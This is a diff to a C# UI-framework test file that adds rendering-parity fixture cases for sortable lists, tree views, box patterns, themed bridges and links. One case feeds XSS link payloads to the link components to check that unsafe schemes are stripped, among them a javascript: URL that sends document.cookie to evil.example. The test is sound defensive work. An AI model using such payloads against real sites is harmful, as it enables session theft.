+            new SortAnnouncements("Pressione Espaço & solte \"já\".", "Took {0}.", "{0} now {1}/{2} in {3}.", "{0} in {1}.",
+                "Not there.", "Left {0} at {1}.", "Left {0} in {1}.", "Back <{0}>."))
+        {
+            Group = "board",
+            OnHovered = _ => { },
+        }, NoPresses),
+        // A list with a look of its own (#1602): each member it sets on its element, for the controller to lay over
+        // the browser's theme.
+        ("sortable-styled", new Sortable(Stack(0, new SortableItem(new Text("a", TypeRole.BodyM, Theme.TextPrimary), "a")),
+            "todo", _ => { }, style: new SortableTheme { LiftedOpacity = 0.25f, CopyElevation = 5, MaxLean = 0 }), NoPresses),
         ("accordion-switches", new Accordion([
             new AccordionItem("One") { Content = new Text("body one", TypeRole.BodyM, Theme.TextPrimary) },
             new AccordionItem("Two") { Content = new Text("body two", TypeRole.BodyM, Theme.TextPrimary) },
         ], 0), [1]),
+        // A TREE (#1529, #1530): a role="tree" host whose items are div treeitems with their level and
+        // place, not wrapped in rows. The first press opens the folder and the second presses the item
+        // it showed, so the frames pin the open state and the keyboard's item moving with a press.
+        ("tree-opens", new TreeView([
+            new TreeNode("src", "src")
+            {
+                Children = [new TreeNode("src/App.cs", "App.cs") { IsLeaf = true }, new TreeNode("src/Ui.cs", "Ui.cs") { IsLeaf = true }],
+            },
+            new TreeNode("README.md", "README.md") { IsLeaf = true },
+        ], "src/Ui.cs") { Label = "Files" }, [0, 1]),
+        // A tree that moves its nodes (#1533): a nesting sortable around the composite, and each node row an item,
+        // marked the same on both sides (the list's id, axis and nesting, each row's id), and keyed by its node.
+        ("tree-moves", new TreeView([
+            new TreeNode("src", "src")
+            {
+                Children = [new TreeNode("src/App.cs", "App.cs") { IsLeaf = true }],
+            },
+            new TreeNode("README.md", "README.md") { IsLeaf = true },
+        ]) { Label = "Files", ExpandedKeys = ["src"], OnMoved = _ => Task.CompletedTask }, NoPresses),
 
         // A COMPOSITE, and the first case here whose tree is a grid: 31 cells, seven column
         // headers, a roving tab order, and a selection stated as an attribute. Pinned under a
@@ -230,24 +569,39 @@ public class ComponentParityFixtureTests
         // chevrons come first in tree order — so this picks July 1st over the 17th.
         ("calendar-picks-a-day", new eQuantic.UI.Components.Calendar(new DateOnly(2026, 7, 17)), [2]),
 
+        // LINKS AND THEIR SCHEMES (#1286): a Link, a run that links and a Markdown link carry a destination
+        // whose scheme an href may carry, and write none for any other, folded as a browser folds it.
+        ("links-with-schemes", Stack(Space.S2,
+            new Link("javascript:alert(1)", new Text("script", TypeRole.BodyM, Theme.TextPrimary)),
+            new Link(" JaVa\tScRiPt:alert(1)", new Text("folded", TypeRole.BodyM, Theme.TextPrimary)),
+            new Link("mailto:team@example.com", new Text("mail", TypeRole.BodyM, Theme.TextPrimary)),
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
+                    new TextRun("data") { Destination = "data:text/html,<script>alert(1)</script>" },
+                    new TextRun("vb") { Destination = "VBSCRIPT:msgbox" },
+                    new TextRun("call") { Destination = "tel:+351210000000" },
+                    new TextRun("web") { Destination = "HTTPS://example.com" },
+                    new TextRun("here") { Destination = "#top" },
+                    new TextRun("next") { Destination = "docs/next?page=2" },
+                ]),
+            new Markdown("[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)")),
+            NoPresses),
+
         // LINKS UNDER A LANGUAGE (LinkLanguages): a Link and a run that links each carry the active
         // language on an app-internal href and warm it on hover, and leave somebody else's alone,
         // a protocol-relative one included. The run took its destination as written (#505).
         ("links-in-portuguese", Stack(Space.S2,
             new Link("/", new Text("home", TypeRole.BodyM, Theme.TextPrimary)),
             new Link("//cdn.example.com/x", new Text("cdn", TypeRole.BodyM, Theme.TextPrimary)),
-            new Text("", TypeRole.BodyM, Theme.TextPrimary)
-            {
-                Spans =
-                [
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
                     new TextRun("Read the "),
                     new TextRun("terms") { Destination = "/terms" },
                     new TextRun(", the "),
                     new TextRun("docs") { Destination = "https://example.com/docs" },
                     new TextRun(" and the "),
                     new TextRun("cdn") { Destination = "//cdn.example.com/x" },
-                ],
-            }), NoPresses),
+                ])), NoPresses),
 
         // A ZERO WEIGHT (#680): the server raised it to 1 while the twin wrote the zero, so the two
         // disagreed about whether the item grows. At a basis it keeps the basis; without one it
@@ -321,6 +675,34 @@ public class ComponentParityFixtureTests
 
     /// <summary>The card of the hover-lift cases: every shadow part, a pattern layer and a resting
     /// transform at its base, and a hover and a focus that change each of them.</summary>
+    /// <summary>A collapsing header over two boxes: one that names every member a collapsed look can, over a resting
+    /// look of its own and a transition that must leave the named members out, and a fill with a hover.</summary>
+    private static VisualNode CollapsedBoxes(bool simulated)
+    {
+        VisualNode header = new Pinned(Stack(0,
+            new Box(new BoxStyle
+            {
+                Width = 96, Height = 96, Opacity = 0.8f, Background = Theme.Surface,
+                Transition = new TransitionSpec(StyleChannels.Colors | StyleChannels.Opacity | StyleChannels.Transform),
+                Shadows = [new ShadowSpec(2, 4, 0, Theme.Border)],
+                Scrolled = new StyleDiff { Opacity = 0.3f },
+                Collapsed = new StyleDiff
+                {
+                    Opacity = 0, Background = Theme.SurfaceSubtle, Foreground = Theme.TextPrimary,
+                    BorderColor = Theme.Border, BackdropBlur = 12,
+                    Transform = Transform2D.Translate(0, -8) with { RotationDegrees = 90, ScaleX = 0.5f, ScaleY = 0.5f },
+                    Shadows = [new ShadowSpec(4, 8, 0, Theme.FocusRing), new ShadowSpec(1, 2, 3, Theme.Border)],
+                },
+            }),
+            new Box(new BoxStyle
+            {
+                Width = 80, Height = 32, Background = Theme.SurfaceSubtle,
+                Collapsed = new StyleDiff { Background = Theme.Surface, Elevation = 2 },
+                Hover = new StyleDiff { Background = Theme.SurfaceHighlight },
+            }))) { CollapseExtent = 144 };
+        return simulated ? new Simulated(SimulatedState.Hovered, header) : header;
+    }
+
     private static Box HoverLift() => new(new BoxStyle
     {
         Width = 40,
@@ -330,7 +712,7 @@ public class ComponentParityFixtureTests
         Shadow = new ShadowSpec(0, 24, 0, Theme.FocusRing),
         Shadows = [new ShadowSpec(2, 4, 0, Theme.Border), new ShadowSpec(0, 0, 0, Theme.Border)],
         InsetHighlight = Theme.SurfaceSubtle,
-        Pattern = new GridPattern(16, Theme.Border),
+        Patterns = [new GridPattern(16, Theme.Border)],
         Transform = Transform2D.Rotate(2),
         Hover = new StyleDiff
         {
@@ -343,6 +725,88 @@ public class ComponentParityFixtureTests
         },
         Focus = new StyleDiff { Elevation = 0, Transform = Transform2D.Scale(1) },
     });
+
+    /// <summary>The tile of the pattern cases: a solid shape, an inherited one at 55% and a two-stop run.</summary>
+    private static readonly VectorDrawing TileArt = new(0, 0, 24, 16,
+    [
+        new VectorShape("M0 0H12V8H0Z", VectorPaint.Solid(Color.FromRgb(0xC8, 0x79, 0x6B))),
+        new VectorShape("M12 0H24V8H12Z", new VectorPaint(VectorPaintKind.Inherit, Color.Black.WithOpacity(0.55f))),
+        new VectorShape("M0 8H24V16H0Z", VectorPaint.Gradients(VectorPaintKind.LinearGradient,
+            new VectorGradient(0, 0, 1, 0, 0, false,
+                [new VectorStop(0, Color.FromRgb(255, 0, 0)), new VectorStop(1, Color.FromRgb(0, 0, 255))]))),
+    ]);
+
+    private static Box BoxPatterns() => new(new BoxStyle
+    {
+        Width = 320,
+        Height = 200,
+        BorderWidth = 2,
+        BorderColor = Theme.Border,
+        Gradient = new LinearGradient(Theme.Scrim, new ColorToken(Color.Transparent)),
+        Glow = new RadialGradient(Theme.Colors(Variant.Info).Base, new ColorToken(Color.Transparent), 0.5f, 0.5f, 200, 120),
+        Patterns =
+        [
+            new GridPattern(24, Theme.Border, 2) { Area = BoxArea.Border, ClipTo = BoxArea.Padding, Attachment = TileAttachment.Window },
+            new DrawingPattern(TileArt, TileLength.Fraction(0.25f), 40, new ColorToken(Color.FromRgb(0x33, 0x44, 0x55)))
+            {
+                HorizontalRepeat = TileRepeat.Once,
+                VerticalRepeat = TileRepeat.Spaced,
+                Anchor = new Point(0.5f, 1),
+                Offset = new Point(12, -8),
+                Area = BoxArea.Content,
+                ClipTo = BoxArea.Padding,
+                Attachment = TileAttachment.Window,
+                Opacity = 0.5f,
+            },
+            new ImagePattern("img/a\"b.png")
+            {
+                Fit = ImageFit.Cover,
+                HorizontalRepeat = TileRepeat.Fitted,
+                Anchor = new Point(1, 0),
+                Area = BoxArea.Border,
+                ClipTo = BoxArea.Content,
+            },
+        ],
+    });
+
+    private static Box BoxPatternThemed() => new(new BoxStyle
+    {
+        Width = 320,
+        Height = 200,
+        Patterns =
+        [
+            new DrawingPattern(TileArt, 48),
+            new DrawingPattern(TileArt, 48, tint: Theme.TextMuted),
+            new ImagePattern("img/linen.png", 120) { DarkSource = "img/linen-dark.png" },
+        ],
+    });
+
+    /// <summary>The stack of the directionality cases: a box with more padding at its start and a border at its
+    /// start, a box padded alike on both sides, and a child positioned at the start.</summary>
+    private static Primitives.Stack StartAndEnd()
+    {
+        var stack = new Primitives.Stack();
+        stack.Add(new Box(new BoxStyle
+        {
+            Width = 200, Height = 100, Padding = new EdgeInsets(24, 8, 8, 4),
+            BorderWidth = 2, BorderColor = Theme.Border, BorderSides = BorderSides.Start,
+        }, new Box(new BoxStyle { Width = 40, Height = 40, Padding = new EdgeInsets(8, 4, 8, 4) })));
+        stack.Add(new Positioned(new Text("start", TypeRole.BodyM, Theme.TextPrimary), top: 8, start: 16));
+        return stack;
+    }
+
+    /// <summary>The stack of the shifted-centre case: a child at half the stack's width, moved back half its own.</summary>
+    private static Primitives.Stack ShiftedCentre()
+    {
+        var stack = new Primitives.Stack();
+        stack.Add(new Box(new BoxStyle { Width = 200, Height = 100 }));
+        stack.Add(new Positioned(new Text("centre", TypeRole.BodyM, Theme.TextPrimary), top: 8)
+        {
+            StartFraction = 0.5f,
+            ShiftX = -0.5f,
+        });
+        return stack;
+    }
 
     /// <summary>The card of the pressable-through-wrappers case.</summary>
     private static Box LiftCard() => new(new BoxStyle { Width = 40, Height = 40, Background = Theme.Surface });
@@ -362,7 +826,8 @@ public class ComponentParityFixtureTests
     }
 
     /// <summary>The control of the control-states cases: a raised surface with a hover, a focus and a
-    /// press, each changing what the others do not, and the pressed fill it has always had.</summary>
+    /// press, each changing what the others do not, and the pressed fill it has always had, in its
+    /// own Pressed diff since #616.</summary>
     private static Pressable ControlStates() => new(new Box(new BoxStyle
     {
         Width = 40,
@@ -371,16 +836,24 @@ public class ComponentParityFixtureTests
         Elevation = 2,
         Hover = new StyleDiff { Elevation = 3 },
         Focus = new StyleDiff { BorderColor = Theme.FocusRing, BorderWidth = 2, Opacity = 0.95f },
-        Pressed = new StyleDiff { Transform = Transform2D.Scale(0.985f), Elevation = 1 },
-    }), () => { })
+        Pressed = new StyleDiff
+        {
+            Transform = Transform2D.Scale(0.985f), Elevation = 1, Background = Theme.SurfaceSubtle,
+        },
+    }), () => { });
+
+    private static Pressable NestedControlStates() => new(new Box(new BoxStyle
     {
-        PressedBackground = Theme.SurfaceSubtle,
-    };
+        Width = 80,
+        Height = 48,
+        Background = Theme.Surface,
+        Focus = new StyleDiff { Opacity = 0.9f },
+        Pressed = new StyleDiff { Background = Theme.SurfaceSubtle },
+    }, ControlStates()), () => { });
 
     private static Pressable DisabledControlStates() => new(ControlStates().Child, () => { })
     {
         Disabled = true,
-        PressedBackground = Theme.SurfaceSubtle,
     };
 
     private static eQuantic.UI.Spreadsheets.Spreadsheet Sheet()
@@ -395,6 +868,18 @@ public class ComponentParityFixtureTests
 
     /// <summary>A sheet whose B2 is being edited from its value, with part of the entry selected: the cell's
     /// editor draws the entry, the band under the selection and the caret.</summary>
+    /// <summary>A sheet whose name box was given the keyboard, B0 typed into it and Enter pressed: a Go To that
+    /// names nothing, so the box keeps B0 and is invalid.</summary>
+    private static eQuantic.UI.Sheet.SheetController NamedNothing()
+    {
+        var sheet = new eQuantic.UI.Sheet.SheetController(rows: 30, cols: 6);
+        var box = (eQuantic.UI.Primitives.ICodeSurfaceModel)sheet.NameBox;
+        box.FocusChanged(true);
+        box.HandleText("B0");
+        box.HandleKey("Enter", KeyModifiers.None, eQuantic.UI.Primitives.KeyboardConvention.Standard, null);
+        return sheet;
+    }
+
     private static eQuantic.UI.Sheet.SheetController Editing()
     {
         var sheet = new eQuantic.UI.Sheet.SheetController(rows: 30, cols: 6);
@@ -436,6 +921,18 @@ public class ComponentParityFixtureTests
         Current = new TableRange(3, 2),
     };
 
+    /// <summary>A table view with no label and no role, a group: the likely case, since both are optional, whose
+    /// reading order owns its cells as a table's rows do (#1331, #1426).</summary>
+    private static TableView UnlabelledGroup() => new(new UniformTableSpans(3, 28), new UniformTableSpans(2, 96),
+        (row, column) => new Text($"{row}:{column}", TypeRole.Caption, Theme.TextPrimary));
+
+    /// <summary>A table with no label, which a reader still reads as rows of cells.</summary>
+    private static TableView Unlabelled() => new(new UniformTableSpans(3, 28), new UniformTableSpans(2, 96),
+        (row, column) => new Text($"{row}:{column}", TypeRole.Caption, Theme.TextPrimary))
+    {
+        Role = TableRole.Table,
+    };
+
     private static TableView TableGrid() => new(new UniformTableSpans(6, 28), new UniformTableSpans(4, 96),
         (row, column) => new Text($"{row}:{column}", TypeRole.Caption, Theme.TextPrimary))
     {
@@ -448,6 +945,38 @@ public class ComponentParityFixtureTests
             Columns = 2,
         }],
     };
+
+    /// <summary>
+    /// The bridges under parity (review of #2315), each a <see cref="VisualNodeComponent"/> in a theme of its own: one
+    /// whose code face differs from the document's carries the scope on its root, a styled list inside one is scoped
+    /// once, and one whose faces are the document's writes nothing. The twin renders its own bridge in the same theme.
+    /// </summary>
+    private static IEnumerable<(string Name, VisualNode Node, IAppTheme? Theme, IAppTheme? Document)> BridgeCases() =>
+    [
+        ("bridge-faces-differ", FacedLines(), new SubtreeFacesTheme(Theme, text: null, SubtreeFacesTheme.VictorMono), null),
+        ("bridge-faces-equal", FacedLines(), new SubtreeFacesTheme(Theme, text: null, mono: null), null),
+        ("bridge-styled-list", new List([new ListItem("Inbox")], style: new ListTheme { ItemHeight = 61 }),
+            new SubtreeFacesTheme(Theme, text: null, SubtreeFacesTheme.VictorMono), null),
+        // A bridge with no theme of its own, in a document whose text face is not Photon's, holding a section with
+        // the document's faces: both producers draw the bridge in the document's theme, and the section writes nothing.
+        ("bridge-themeless-in-a-faced-document", new Primitives.Theme(FacedDocument, FacedLines()), null, FacedDocument),
+    ];
+
+    /// <summary>A document whose text face is its own: Photon's theme with "Atkinson Hyperlegible Next".</summary>
+    private static readonly IAppTheme FacedDocument =
+        new SubtreeFacesTheme(Theme, new FontFamily("Atkinson Hyperlegible Next"), mono: null);
+
+    /// <summary><paramref name="node"/> drawn by a bridge in <paramref name="theme"/>, or in none of its own, in a render
+    /// whose document is <paramref name="document"/>'s, or <see cref="Theme"/>'s, atomized as the server writes it.</summary>
+    private static HtmlNode Bridged(VisualNode node, IAppTheme? theme, IAppTheme? document)
+    {
+        using (RenderChannels.BridgeWith(new RenderChannels(document ?? Theme)))
+            return new VisualNodeComponent(node, theme).Render();
+    }
+
+    /// <summary>The text and the code of the face cases: a column of a paragraph and a line of code.</summary>
+    private static VisualNode FacedLines() => Stack(Space.S2, new Text("Pricing", TypeRole.BodyM, Theme.TextPrimary),
+        new Text("let x = 1;", TypeRole.BodyM, Theme.TextPrimary, mono: true));
 
     private static VisualNode Stack(float gap, params VisualNode[] children)
     {
@@ -480,15 +1009,17 @@ public class ComponentParityFixtureTests
         {
             foreach (var (name, node, presses) in Cases())
             {
-                RenderContext.SetLinkPolicy(LinkLanguages.TryGetValue(name, out var language)
+                Func<string, string>? linkPolicy = LinkLanguages.TryGetValue(name, out var language)
                     ? path => path == "/" ? $"/{language}" : $"/{language}{path}"
-                    : null);
-                json[name] = JsonValue.List(Frames(node, presses).Select(Canonical));
+                    : null;
+                json[name] = JsonValue.List(Frames(node, presses, linkPolicy).Select(Canonical));
             }
+            // A bridge drawn in a theme of its own, in a render whose document is Photon's (#2300, review of #2315).
+            foreach (var (name, node, theme, document) in BridgeCases())
+                json[name] = JsonValue.List([Canonical(Bridged(node, theme, document))]);
         }
         finally
         {
-            RenderContext.SetLinkPolicy(null);
             CultureInfo.CurrentCulture = previousCulture;
             CultureInfo.CurrentUICulture = previousUiCulture;
         }
@@ -506,14 +1037,76 @@ public class ComponentParityFixtureTests
             + "with EQ_UPDATE_PARITY_FIXTURE=1 once the twin agrees");
     }
 
+    /// <summary>
+    /// A FRAME OF A LIVE TREE lowers the tree the server draws. <see cref="MarkupHost"/> lowers each
+    /// component from what its position built rather than building it again, which is what a host that
+    /// draws more than once needs: a component test, and the server's owner of a request, whose prefetch
+    /// rounds are frames. Its first frame must be the markup <see cref="WebRealizer.Lower(VisualNode, IAppTheme, float, StyleSink?, Density, ComponentBoundary?)"/> writes,
+    /// byte for byte, at every size class: an arm the element does not hold lowers as it always did.
+    /// The markup is compared whole, not canonically, so attribute order counts.
+    /// <para>
+    /// Hydration's unmeasured mark included. It says a component built on widths nobody measured, and
+    /// in a frame the owner built every component before any lowered, so the host's measurer notes
+    /// which build asked and the lowering reads it there: a case whose mark lands on another element,
+    /// or on none, fails here.
+    /// </para>
+    /// </summary>
+    [Fact]
+    public void TheFirstFrameOfALiveTree_LowersTheMarkupTheServerWrites()
+    {
+        var previousCulture = CultureInfo.CurrentCulture;
+        var previousUiCulture = CultureInfo.CurrentUICulture;
+        CultureInfo.CurrentCulture = new CultureInfo("en-US");
+        CultureInfo.CurrentUICulture = new CultureInfo("en-US");
+        try
+        {
+            var marked = 0;
+            // Two constructions of every case: the server's lowering builds the one it is handed,
+            // and the frame must start from instances nobody built.
+            foreach (var ((name, drawnOnce, _), (_, framed, _)) in Cases().Zip(Cases()))
+            {
+                // Both atomized, as the server lowers either: the one drawn once with no frame at all.
+                var once = HtmlRenderer.RenderNode(WebRealizer.Lower(drawnOnce, Theme, 1f, new StyleSink()).Render());
+
+                var host = new MarkupHost(Theme);
+                host.Build(framed);
+                var frame = HtmlRenderer.RenderNode(host.Lower(new RenderChannels(Theme)).Render());
+                host.EndFrame();
+                host.Owner.UnmountAll();
+
+                frame.Should().Be(once, $"the first frame of \"{name}\" is what the server draws");
+                if (once.Contains($"data-{WebLoweringVisitor.UnmeasuredMark}", StringComparison.Ordinal)) marked++;
+            }
+
+            marked.Should().BePositive("a case built on widths nobody measured carries the mark, so the comparison covers it");
+        }
+        finally
+        {
+            CultureInfo.CurrentCulture = previousCulture;
+            CultureInfo.CurrentUICulture = previousUiCulture;
+        }
+    }
+
     /// <summary>Every frame of a case: the lowering, then the lowering after each press. Lowering
     /// goes through a STYLE SINK, which is the path SSR takes — declarations become atomic classes
     /// instead of inline style, and the client always atomizes, so lowering without one would
     /// compare two representations of the same styling and call it a divergence, while hiding the
-    /// thing that matters, which is the class HASH agreeing.</summary>
-    private static IEnumerable<HtmlNode> Frames(VisualNode node, int[] presses)
+    /// thing that matters, which is the class HASH agreeing. A case lowered in a language is lowered
+    /// inside a render whose channels carry the language's link policy, as the server lowers it.</summary>
+    private static IEnumerable<HtmlNode> Frames(VisualNode node, int[] presses, Func<string, string>? linkPolicy)
     {
-        var frame = WebRealizer.Lower(node, Theme, 1f, new StyleSink()).Render();
+        HtmlElement Lower()
+        {
+            if (linkPolicy is null) return WebRealizer.Lower(node, Theme, 1f, new StyleSink());
+            var channels = new RenderChannels(Theme, linkPolicy: linkPolicy);
+            var lowered = MarkupHost.DrawOnce(node, Theme, 1f, channels);
+            // A render declares its paint servers beside the page, where the twin writes them inline:
+            // a case in a language compares its links, so it paints with none.
+            channels.Gradients.IsEmpty.Should().BeTrue("a case lowered in a language paints with no gradient");
+            return lowered;
+        }
+
+        var frame = Lower().Render();
         ReferencesResolve(frame);
         yield return frame;
         foreach (var index in presses)
@@ -526,7 +1119,7 @@ public class ComponentParityFixtureTests
             // failing is worth more than reflection quietly accepting anything.
             if (handlers[index] is Action press) press();
             else handlers[index].DynamicInvoke();
-            frame = WebRealizer.Lower(node, Theme, 1f, new StyleSink()).Render();
+            frame = Lower().Render();
             ReferencesResolve(frame);
             yield return frame;
         }
@@ -567,7 +1160,10 @@ public class ComponentParityFixtureTests
 
         void Walk(HtmlNode node)
         {
-            if (node.Attributes.TryGetValue("id", out var id) && id is not null) ids.Add(id);
+            // An id is one element's: a second one makes every reference resolve to the first, so a reader in a
+            // second table heard the first table's cells (#1115).
+            if (node.Attributes.TryGetValue("id", out var id) && id is not null)
+                ids.Add(id).Should().BeTrue($"the id {id} must be one element's, or what names it reaches the first");
             foreach (var name in new[] { "aria-activedescendant", "aria-controls", "aria-labelledby",
                          "aria-describedby", "aria-owns" })
                 if (node.Attributes.TryGetValue(name, out var value) && value is not null)
